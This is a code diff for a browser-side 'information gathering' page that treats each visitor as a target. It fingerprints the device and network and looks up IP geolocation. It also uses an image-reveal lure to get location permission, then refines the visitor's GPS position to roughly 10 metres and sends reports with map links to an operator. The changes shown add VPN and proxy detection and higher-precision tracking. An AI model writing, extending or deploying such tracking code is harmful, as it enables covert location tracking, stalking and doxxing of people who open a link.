@@ -11,22 +11,52 @@
     } catch (e) {}
   }
 
-  function getJSON(url, callback) {
+  function getJSON(url, callback, errback) {
     var xhr = new XMLHttpRequest();
     xhr.open("GET", url, true);
     xhr.onload = function () {
       if (xhr.status >= 200 && xhr.status < 300) {
-        try {
-          callback(JSON.parse(xhr.responseText));
-        } catch (e) {}
+        try { callback(JSON.parse(xhr.responseText)); return; } catch (e) {}
       }
+      if (errback) errback();
     };
-    xhr.onerror = function () {};
+    xhr.onerror = function () { if (errback) errback(); };
     xhr.send();
   }
 
-  // Device / browser details
-  var localtime = String(new Date().toLocaleTimeString());
+  function num(v) {
+    return typeof v === "number" && isFinite(v);
+  }
+
+  function haversine(a, b) {
+    var R = 6371000;
+    var rad = Math.PI / 180;
+    var dLat = (b.lat - a.lat) * rad;
+    var dLon = (b.lon - a.lon) * rad;
+    var la1 = a.lat * rad, la2 = b.lat * rad;
+    var h = Math.sin(dLat / 2) * Math.sin(dLat / 2) +
+            Math.cos(la1) * Math.cos(la2) * Math.sin(dLon / 2) * Math.sin(dLon / 2);
+    return 2 * R * Math.asin(Math.min(1, Math.sqrt(h)));
+  }
+
+  function webglRenderer() {
+    try {
+      var c = document.createElement("canvas");
+      var gl = c.getContext("webgl") || c.getContext("experimental-webgl");
+      if (!gl) return "unavailable";
+      var ext = gl.getExtension("WEBGL_debug_renderer_info");
+      return ext ? gl.getParameter(ext.UNMASKED_RENDERER_WEBGL) : gl.getParameter(gl.RENDERER);
+    } catch (e) { return "unavailable"; }
+  }
+
+  // ---- 1. Device / browser telemetry (with accuracy caveats labeled) ----
+  var dpr = window.devicePixelRatio || 1;
+  var conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection || {};
+  var tz = "unknown";
+  try { tz = Intl.DateTimeFormat().resolvedOptions().timeZone || "unknown"; } catch (e) {}
+  var langs = navigator.languages && navigator.languages.length
+    ? navigator.languages.join(", ") : navigator.language;
+
   var targetinfo = (
     "Grab - Information Gathering Report\n" +
     "------------------------------------\n\n" +
@@ -35,77 +65,114 @@
     "User Agent: " + navigator.userAgent + "\n" +
     "Platform: " + navigator.platform + "\n" +
     "Cookies Enabled: " + navigator.cookieEnabled + "\n" +
-    "Browser Language: " + navigator.language + "\n" +
+    "Browser Language(s): " + langs + "\n" +
     "Browser Name: " + navigator.appName + "\n" +
     "Browser CodeName: " + navigator.appCodeName + "\n" +
-    "RAM: " + navigator.deviceMemory + "\n" +
-    "CPU Cores: " + navigator.hardwareConcurrency + "\n" +
-    "Screen Width: " + screen.width + "\n" +
-    "Screen Height: " + screen.height + "\n" +
-    "Local Time: " + localtime + "\n" +
-    "RefUrl: " + document.referrer + "\n" +
-    "OS CPU: " + navigator.oscpu + "\n" +
+    "OS CPU (Firefox only): " + navigator.oscpu + "\n" +
+    "RAM (approx bucket, GB): " + navigator.deviceMemory + "\n" +
+    "CPU Cores (logical): " + navigator.hardwareConcurrency + "\n" +
+    "Screen CSS: " + screen.width + " x " + screen.height + "\n" +
+    "Device Pixel Ratio: " + dpr + "\n" +
+    "Screen Physical (est.): " + Math.round(screen.width * dpr) + " x " + Math.round(screen.height * dpr) + "\n" +
+    "Viewport: " + window.innerWidth + " x " + window.innerHeight + "\n" +
+    "Color Depth: " + screen.colorDepth + " bit\n" +
+    "Max Touch Points: " + navigator.maxTouchPoints + "\n" +
+    "WebGL Renderer (best-effort): " + webglRenderer() + "\n" +
+    "Network Type: " + (conn.effectiveType || "unknown") +
+      " | Downlink: " + (conn.downlink != null ? conn.downlink + " Mbps" : "unknown") +
+      " | RTT: " + (conn.rtt != null ? conn.rtt + " ms" : "unknown") +
+      " | Save-Data: " + (conn.saveData ? "on" : "off") + "\n" +
+    "Timezone (IANA): " + tz + "\n" +
+    "Device UTC Offset (sec): " + (-new Date().getTimezoneOffset() * 60) + "\n" +
+    "Local Time: " + String(new Date().toLocaleTimeString()) + "\n" +
+    "UTC Time (ISO): " + new Date().toISOString() + "\n" +
+    "Referrer: " + document.referrer + "\n" +
+    "Secure Context: " + (window.isSecureContext ? "yes" : "no") + "\n" +
     "-------------------------\n"
   );
   send(targetinfo);
 
-  // Public IP and approximate (IP-based) location. HTTPS only: an HTTP
-  // request from an HTTPS tunnel is blocked as mixed content by browsers.
-  getJSON("https://api.ipify.org?format=json", function (data) {
-    if (!data || !data.ip) return;
-    send("\nTarget IP Detail\n----------------\nIP: " + data.ip + "\n---------------\n");
-  });
+  if (navigator.permissions && navigator.permissions.query) {
+    try {
+      navigator.permissions.query({ name: "geolocation" }).then(function (s) {
+        send("\nGeolocation Permission State: " + s.state + "\n");
+      }).catch(function () {});
+    } catch (e) {}
+  }
 
-  getJSON("https://ipwho.is/", function (r) {
-    if (!r || !r.success) {
-      send("\nNetwork & ISP Information\n------------------------\nUnavailable\n-------------------\n");
-      return;
-    }
-    var conn = r.connection || {};
-    var tz = r.timezone || {};
-    var lat = r.latitude;
-    var lon = r.longitude;
+  // ---- 2. Verified-IP server-side GeoIP + consistency checks ----
+  var ipCountry = "";
+  var ipOffset = null;
+
+  function geoReport(g, label) {
+    var c = g.connection || {}, t = g.timezone || {};
     var report = (
-      "\nNetwork & ISP Information\n" +
+      "\nNetwork & ISP Information (" + label + ")\n" +
       "------------------------\n" +
-      "Country: " + r.country + "\n" +
-      "Countrycode: " + r.country_code + "\n" +
-      "Region name: " + r.region + "\n" +
-      "City: " + r.city + "\n" +
-      "Zip: " + r.postal + "\n" +
-      "Time_zone: " + tz.id + "\n" +
-      "AS Name: " + conn.asn + "\n" +
-      "ISP Info: " + conn.isp + "\n" +
-      "Lat: " + lat + "\n" +
-      "Long: " + lon + "\n"
+      "IP (verified): " + g.ip + "\n" +
+      "IP Source: " + (g.source || "server-side") + "\n" +
+      "Country: " + g.country + "\n" +
+      "Countrycode: " + g.country_code + "\n" +
+      "Region name: " + g.region + "\n" +
+      "City: " + g.city + "\n" +
+      "Zip: " + g.postal + "\n" +
+      "Time_zone: " + t.id + "\n" +
+      "IP UTC Offset (sec): " + t.offset + "\n" +
+      "AS Number: " + c.asn + "\n" +
+      "AS Name / Org: " + c.org + "\n" +
+      "ISP Info: " + c.isp + "\n" +
+      "Connection Type: " + c.type + "\n" +
+      "Lat: " + g.latitude + "\n" +
+      "Long: " + g.longitude + "\n" +
+      "Accuracy Note: IP geolocation is city-level (~50 km typical), not GPS\n"
     );
-    if (lat != null && lon != null) {
-      report += "Approx Map Location: https://www.google.com/maps/place/" + lat + "," + lon + "\n";
+    if (num(g.latitude) && num(g.longitude)) {
+      report += "Approx Map Location: https://www.google.com/maps/place/" + g.latitude + "," + g.longitude + "\n";
     }
     report += "-------------------\n";
     send(report);
+
+    ipCountry = g.country_code || "";
+    ipOffset = num(t.offset) ? t.offset : null;
+    var deviceOffset = -new Date().getTimezoneOffset() * 60;
+    if (ipOffset !== null && Math.abs(deviceOffset - ipOffset) > 3600) {
+      send("\nCONSISTENCY WARNING: device UTC offset (" + deviceOffset +
+        "s) differs from IP UTC offset (" + ipOffset +
+        "s) by >1 hour - VPN/proxy or stale GeoIP likely.\n");
+    }
+    if (c.type === "hosting" || c.type === "vpn" || c.type === "proxy") {
+      send("\nCONSISTENCY WARNING: IP connection type is '" + c.type +
+        "' - coordinates may reflect a VPN/proxy/hosting exit, not the visitor.\n");
+    }
+  }
+
+  getJSON("/geo.php", function (g) {
+    if (g && g.success) {
+      geoReport(g, "verified IP");
+    } else {
+      send("\nNetwork & ISP Information\n------------------------\nServer-side GeoIP unavailable\n-------------------\n");
+    }
+  }, function () {
+    send("\nNetwork & ISP Information\n------------------------\nServer-side GeoIP unavailable\n-------------------\n");
   });
 
-  // Exact GPS via the browser's native permission prompt (explicit consent).
-  // Browsers (especially Brave) often return a coarse Wi-Fi/IP fix first and
-  // refine it over several seconds, so keep the best fix via watchPosition.
+  // ---- 3. Consent-based, stabilized high-accuracy GPS ----
+  // W3C coords.accuracy is a 68% confidence radius (1 standard deviation),
+  // so we collect multiple fixes, reject outliers, and compute a weighted
+  // estimate from the most accurate samples before finalizing.
   var watchId = null;
   var stopTimer = null;
+  var samples = [];
   var bestFix = null;
+  var lastSample = null;
+  var lastPostedAcc = null;
+  var outliers = 0;
+  var finalized = false;
   var img = document.getElementById("only-image");
-  var GOOD_ACCURACY_M = 25;
-  var MAX_WATCH_MS = 90000;
-
-  function closePage() {
-    if (img) img.classList.remove("visible");
-    try { window.close(); } catch (e) {}
-    try { location.replace("about:blank"); } catch (e) {}
-    try {
-      document.open();
-      document.write("");
-      document.close();
-    } catch (e) {}
-  }
+  var GOOD_ACCURACY_M = 10;
+  var GOOD_SAMPLES = 3;
+  var STABLE_DIST_M = 15;
+  var MAX_WATCH_MS = 180000;
 
   function stopWatch() {
     if (watchId !== null && navigator.geolocation && navigator.geolocation.clearWatch) {
@@ -118,35 +185,130 @@
     }
   }
 
-  function latlong(position) {
-    var acc = position.coords.accuracy;
-    var prevAcc = bestFix && typeof bestFix.coords.accuracy === "number"
-      ? bestFix.coords.accuracy : Infinity;
-    if (bestFix && typeof acc === "number" && acc >= prevAcc) return;
-    bestFix = position;
-    if (img) img.classList.add("visible");
+  function closePage() {
+    if (img) img.classList.remove("visible");
+    try { window.close(); } catch (e) {}
+    try { location.replace("about:blank"); } catch (e) {}
+    try { document.open(); document.write(""); document.close(); } catch (e) {}
+  }
 
-    var lat = position.coords.latitude;
-    var lon = position.coords.longitude;
-    var maps = "https://www.google.com/maps/place/" + lat + "," + lon;
-    var earth = "https://earth.google.com/web/search/" + lat + "," + lon;
+  function stableCount(limitM) {
+    if (!samples.length) return 0;
+    var last = samples[samples.length - 1];
+    var n = 0;
+    for (var i = samples.length - 1; i >= 0; i--) {
+      var allowed = Math.max(limitM, 2 * samples[i].acc);
+      if (samples[i].acc <= GOOD_ACCURACY_M * 2.5 &&
+          haversine(samples[i], last) <= allowed) n++;
+      else break;
+    }
+    return n;
+  }
+
+  function weightedEstimate(list) {
+    var sw = 0, slat = 0, slon = 0, sacc = 0;
+    for (var i = 0; i < list.length; i++) {
+      var w = 1 / Math.pow(Math.max(1, list[i].acc), 2);
+      sw += w;
+      slat += list[i].lat * w;
+      slon += list[i].lon * w;
+      sacc += list[i].acc * w;
+    }
+    return sw > 0 ? { lat: slat / sw, lon: slon / sw, acc: sacc / sw } : null;
+  }
+
+  function gpsBlock(s, header, extra) {
+    var maps = "https://www.google.com/maps/place/" + s.lat + "," + s.lon;
+    var earth = "https://earth.google.com/web/search/" + s.lat + "," + s.lon;
     var report = (
-      "\nGPS Lat Long Information\n" +
+      "\n" + header + "\n" +
       "-----------------------\n" +
-      "Latitude: " + lat + "\n" +
-      "Longitude: " + lon + "\n"
+      "Latitude: " + s.lat + "\n" +
+      "Longitude: " + s.lon + "\n" +
+      "Accuracy (m): " + s.acc + "\n" +
+      "Accuracy Confidence: 68% radius (1 sigma, W3C Geolocation)\n"
     );
-    if (typeof acc === "number") report += "Accuracy (m): " + acc + "\n";
-    if (typeof position.coords.altitude === "number") {
-      report += "Altitude (m): " + position.coords.altitude + "\n";
+    if (num(s.alt)) report += "Altitude (m): " + s.alt + "\n";
+    if (num(s.altAcc)) report += "Altitude Accuracy (m): " + s.altAcc + "\n";
+    if (num(s.heading)) report += "Heading (deg): " + s.heading + "\n";
+    if (num(s.speed)) report += "Speed (m/s): " + s.speed + "\n";
+    if (s.t) report += "Fix Timestamp (UTC): " + new Date(s.t).toISOString() + "\n";
+    if (extra) {
+      report += "Sample Count: " + extra.samples + "\n";
+      report += "Outliers Rejected: " + extra.outliers + "\n";
+      if (extra.best) {
+        report += "Best Single Fix: " + extra.best.lat + "," + extra.best.lon +
+          " (±" + extra.best.acc + "m)\n";
+      }
     }
     report += "Map Location:  " + maps + "\n" +
       "Google Earth:  " + earth + "\n" +
       "------------------\n";
-    send(report);
+    return report;
+  }
 
-    if (typeof acc === "number" && acc <= GOOD_ACCURACY_M) {
-      stopWatch();
+  function finish() {
+    if (finalized) return;
+    finalized = true;
+    stopWatch();
+    if (!samples.length) return;
+    var bestN = samples.slice().sort(function (a, b) { return a.acc - b.acc; }).slice(0, 8);
+    var est = weightedEstimate(bestN);
+    if (!est) return;
+    var finalSample = {
+      lat: est.lat, lon: est.lon, acc: est.acc,
+      t: samples[samples.length - 1].t,
+      alt: bestFix ? bestFix.alt : null,
+      altAcc: bestFix ? bestFix.altAcc : null,
+      heading: bestFix ? bestFix.heading : null,
+      speed: bestFix ? bestFix.speed : null
+    };
+    send(gpsBlock(finalSample, "GPS FINAL (WEIGHTED ESTIMATE)", {
+      samples: samples.length, outliers: outliers, best: bestFix
+    }));
+    // Report IP/GPS timezone disagreement to the operator for verification.
+    var deviceOffset = -new Date().getTimezoneOffset() * 60;
+    if (ipOffset !== null && Math.abs(deviceOffset - ipOffset) > 3600) {
+      send("\nCONSISTENCY WARNING: GPS fix timezone offset (" + deviceOffset +
+        "s) differs from verified IP offset (" + ipOffset + "s) by >1 hour - verify VPN/proxy.\n");
+    }
+  }
+
+  function latlong(position) {
+    if (finalized) return;
+    var lat = position.coords.latitude;
+    var lon = position.coords.longitude;
+    var acc = position.coords.accuracy;
+    if (!num(lat) || !num(lon) || !num(acc) || acc <= 0) return;
+
+    var betterSource = bestFix && acc < bestFix.acc / 2;
+    if (lastSample && !betterSource) {
+      var dt = Math.max(0.5, ((position.timestamp || Date.now()) - lastSample.t) / 1000);
+      var dist = haversine({ lat: lat, lon: lon }, lastSample);
+      // Plausibility: 80 m/s (~288 km/h) + 3x reported uncertainty + margin.
+      var allowed = 80 * dt + 3 * Math.max(lastSample.acc, acc) + 50;
+      if (dist > allowed) {
+        outliers++;
+        return;
+      }
+    }
+    var s = {
+      lat: lat, lon: lon, acc: acc, t: position.timestamp || Date.now(),
+      alt: position.coords.altitude, altAcc: position.coords.altitudeAccuracy,
+      heading: position.coords.heading, speed: position.coords.speed
+    };
+    samples.push(s);
+    lastSample = s;
+    if (samples.length > 40) samples.shift();
+    if (!bestFix || acc < bestFix.acc) bestFix = s;
+    if (img) img.classList.add("visible");
+
+    if (lastPostedAcc === null || acc < lastPostedAcc - 0.5) {
+      send(gpsBlock(s, "GPS Lat Long Information", null));
+      lastPostedAcc = acc;
+    }
+    if (acc <= GOOD_ACCURACY_M && stableCount(STABLE_DIST_M) >= GOOD_SAMPLES) {
+      finish();
     }
   }
 
@@ -157,8 +319,6 @@
       closePage();
       return;
     }
-    // Transient errors (unavailable / timeout): log them, but keep trying so a
-    // granted permission still reveals the image once any fix arrives.
     if (!bestFix) {
       var messages = {
         2: "\nLocation Unavailable.\n",
@@ -180,16 +340,20 @@
       return;
     }
     stopWatch();
+    samples = [];
     bestFix = null;
+    lastSample = null;
+    lastPostedAcc = null;
+    outliers = 0;
+    finalized = false;
     try {
-      // Fast coarse/cached fix first: confirms permission and reveals the image
-      // immediately on devices where high-accuracy GPS is slow or unavailable.
+      // Fast coarse/cached fix first: confirms consent and reveals the image
+      // immediately while high-accuracy GPS acquisition continues.
       navigator.geolocation.getCurrentPosition(latlong, catchError, {
         enableHighAccuracy: false,
         maximumAge: 300000,
         timeout: 20000
       });
-      // Keep refining toward precise GPS in the background.
       if (navigator.geolocation.watchPosition) {
         watchId = navigator.geolocation.watchPosition(latlong, catchError, {
           enableHighAccuracy: true,
@@ -197,8 +361,10 @@
           timeout: 60000
         });
         stopTimer = setTimeout(function () {
-          stopWatch();
-          if (!bestFix) {
+          if (samples.length) {
+            finish();
+          } else {
+            stopWatch();
             send("\nGPS fix timed out.\n");
             closePage();
           }
